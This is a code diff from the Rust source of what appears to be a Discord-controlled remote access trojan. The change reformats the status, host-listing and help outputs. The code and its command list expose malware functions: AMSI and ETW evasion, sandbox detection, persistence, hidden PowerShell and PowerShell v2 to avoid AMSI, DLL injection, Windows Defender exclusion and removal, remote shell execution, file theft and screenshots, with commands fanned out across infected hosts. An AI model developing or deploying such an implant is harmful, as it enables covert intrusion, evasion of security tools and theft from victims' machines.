@@ -6,9 +6,7 @@ use crate::net;
 use crate::os;
 
 use super::run::{restart, Ctx};
-use super::util::{
-    hhmm, host_name, is_elevated, is_hex64, pe_is_dll, sandbox_score, uptime, valid_pe,
-};
+use super::util::{is_elevated, is_hex64, pe_is_dll, sandbox_score, uptime, valid_pe};
 use super::VERSION;
 
 pub fn handle(ctx: &Ctx, cmd: &str, files: &[String], msg_id: &str) -> cmd::Out {
@@ -20,7 +18,6 @@ pub fn handle(ctx: &Ctx, cmd: &str, files: &[String], msg_id: &str) -> cmd::Out 
     };
     match name {
         "status" => {
-            use crate::net::discord::esc;
             let s = ctx.st.lock().unwrap();
             let auth = s.get("auth").unwrap_or_else(|| {
                 let a = ctx.client.auth_status();
@@ -35,77 +32,135 @@ pub fn handle(ctx: &Ctx, cmd: &str, files: &[String], msg_id: &str) -> cmd::Out 
             let how = s.get("chan_how").unwrap_or_default();
             let allow = s.get("allow").unwrap_or_else(|| "all".into());
             let mode = if os::persist::is_dll() { "dll" } else { "exe" };
-            let elev = u8::from(is_elevated());
-            let sandbox = sandbox_score();
             let (etw, amsi) = os::evasion::report();
-            let sc = os::syscalls::direct();
-            let color = if s.get("token_err").is_some() || s.get("guild_err").is_some() {
-                0xE74C3C
-            } else if auth != "0" || persist != "ok" {
-                0xE67E22
-            } else {
-                0x2ECC71
-            };
-            let mut desc = String::new();
+            let mut rows = vec![
+                ("PID".to_string(), std::process::id().to_string()),
+                ("UPTIME".into(), format!("{}s", uptime())),
+                ("VERSION".into(), VERSION.into()),
+                ("AUTH".into(), auth.clone()),
+                ("PERSIST".into(), persist.clone()),
+                ("MODE".into(), mode.into()),
+                ("ELEV".into(), u8::from(is_elevated()).to_string()),
+                ("SANDBOX".into(), sandbox_score().to_string()),
+                (
+                    "SYSCALLS".into(),
+                    u8::from(os::syscalls::direct()).to_string(),
+                ),
+                ("ETW".into(), u8::from(etw).to_string()),
+                ("AMSI".into(), u8::from(amsi).to_string()),
+                ("ALLOW".into(), allow),
+                ("CHAN".into(), format!("{chan} ({how})")),
+            ];
             if let Some(c) = s.get("crash") {
-                desc.push_str(&format!("crash `{c}`\n"));
+                rows.push(("CRASH".into(), c));
             }
             if s.get("guild_err").is_some() {
-                desc.push_str("guild: invalid\n");
+                rows.push(("GUILD".into(), "invalid".into()));
             }
             if s.get("token_err").is_some() {
-                desc.push_str("token: placeholder\n");
+                rows.push(("TOKEN".into(), "placeholder".into()));
             }
-            let d = if desc.is_empty() {
-                String::new()
+            out.text = rows
+                .iter()
+                .map(|(k, v)| format!("{k:<10}{v}"))
+                .collect::<Vec<_>>()
+                .join("\n");
+            out.code = true;
+            out.level = if s.get("token_err").is_some() || s.get("guild_err").is_some() {
+                cmd::Level::Error
+            } else if auth != "0" || persist != "ok" {
+                cmd::Level::Warning
             } else {
-                format!("\"description\":{},", esc(desc.trim_end()))
+                cmd::Level::Success
             };
-            let f = |name: &str, value: String, inline: bool| {
-                format!(
-                    "{{\"name\":\"{name}\",\"value\":{},\"inline\":{inline}}}",
-                    esc(&value)
-                )
-            };
-            let fields = vec![
-                f("PID", std::process::id().to_string(), true),
-                f("Uptime", format!("{}s", uptime()), true),
-                f("Version", VERSION.into(), true),
-                f("Auth", auth, true),
-                f("Persistence", persist, true),
-                f("Mode", mode.into(), true),
-                f("Channel", format!("`{chan}` ({how})"), false),
-                f("Allowlist", format!("`{allow}`"), false),
-                f("Elevation", elev.to_string(), true),
-                f("Sandbox", sandbox.to_string(), true),
-                f("Syscalls", u8::from(sc).to_string(), true),
-                f("ETW", u8::from(etw).to_string(), true),
-                f("AMSI", u8::from(amsi).to_string(), true),
-            ]
-            .join(",");
-            out.text.clear();
-            out.embed = Some(format!(
-                "{{\"title\":\"Status\",\"color\":{color},{d}\
-                 \"fields\":[{fields}],\"footer\":{{\"text\":{}}}}}",
-                esc(&format!("{} · v{} · {}", host_name(), VERSION, hhmm()))
-            ));
-            if color != 0x2ECC71 {
-                out.level = cmd::Level::Warning;
-            }
         }
         "ls" | "id" => {
             let s = ctx.st.lock().unwrap();
-            // the reply prefix is the host already; the row is secondary info
-            out.text = format!(
-                "-# node `{}` · {} · mode {}",
-                s.get("node").unwrap_or_default(),
-                if is_elevated() { "elev" } else { "user" },
-                if os::persist::is_dll() { "dll" } else { "exe" }
-            );
+            let rows = [
+                ("NODE", s.get("node").unwrap_or_default()),
+                (
+                    "USER",
+                    if is_elevated() {
+                        "elev".into()
+                    } else {
+                        "user".into()
+                    },
+                ),
+                (
+                    "MODE",
+                    if os::persist::is_dll() {
+                        "dll".into()
+                    } else {
+                        "exe".into()
+                    },
+                ),
+            ];
+            out.text = rows
+                .iter()
+                .map(|(k, v)| format!("{k:<6}{v}"))
+                .collect::<Vec<_>>()
+                .join("\n");
+            out.code = true;
         }
         "help" => {
-            out.text = "selectors\n!ls  !all <cmd>  !sel <node|host> <cmd>  !host <substr> <cmd>\n\ncommands\n!status !ip !shell <line> !cmd <line> !exec <p> [a]\n!psh <c> !psh2 <c> !screenshot !get <p> !put <p>\n!sleep <s> !kill !token [<t>|clear] !guild <id> !chan <id>\n!allow <id> !deny <id> !update <url> <hmac> !rollback\n!watchdog [on|system|off] !evasion !clean\n!defender [status|list|exclude|remove]\n!inject <pid> <dll> !mods <pid> !uninstall !exit"
-                .into();
+            let rows = [
+                ("-- select", ""),
+                ("!ls", "this host"),
+                ("!all <cmd>", "every host"),
+                ("!sel <node|host> <cmd>", "matching hosts"),
+                ("!host <substr> <cmd>", "hostname contains"),
+                ("", ""),
+                ("-- session", ""),
+                ("!status", "health summary"),
+                ("!ip", "public IP"),
+                ("!sleep <s>", "park the link"),
+                ("!kill", "kill the running command"),
+                ("!exit", "stop this agent"),
+                ("", ""),
+                ("-- exec", ""),
+                ("!shell <line>", "own shell: | ; && > %VAR%"),
+                ("!cmd <line>", "cmd /c line"),
+                ("!exec <prog> [args]", "direct spawn"),
+                ("!psh <line>", "PowerShell hidden"),
+                ("!psh2 <line>", "PowerShell v2 (no AMSI)"),
+                ("", ""),
+                ("-- files", ""),
+                ("!get <path>", "download a file"),
+                ("!put <path> + attachment", "upload a file"),
+                ("!screenshot", "screen capture"),
+                ("", ""),
+                ("-- access", ""),
+                ("!allow <id|all|clear>", "allowlist senders"),
+                ("!deny <id>", "drop from the allowlist"),
+                ("!token [<t>|clear]", "override the bot token"),
+                ("!guild <id>", "switch guild"),
+                ("!chan <id>", "pin channel"),
+                ("", ""),
+                ("-- maintenance", ""),
+                ("!update <src> <hmac>", "signed update"),
+                ("!rollback", "restore the previous image"),
+                ("!watchdog [on|system|off]", "recovery task"),
+                ("!evasion", "patch state"),
+                ("!clean", "scrub leftover files"),
+                ("!defender [status|list|exclude|remove]", "Defender state"),
+                ("!inject <pid> <dll>", "load a DLL"),
+                ("!mods <pid>", "list modules"),
+                ("!uninstall", "remove everything"),
+            ];
+            out.text = rows
+                .iter()
+                .map(|(k, v)| {
+                    if k.starts_with("--") {
+                        k.to_string()
+                    } else if v.is_empty() {
+                        String::new()
+                    } else {
+                        format!("{k:<40}{v}")
+                    }
+                })
+                .collect::<Vec<_>>()
+                .join("\n");
+            out.code = true;
         }
         "shell" => out = cmd::run_shell(arg),
         "cmd" => out = cmd::run_cmd(arg),
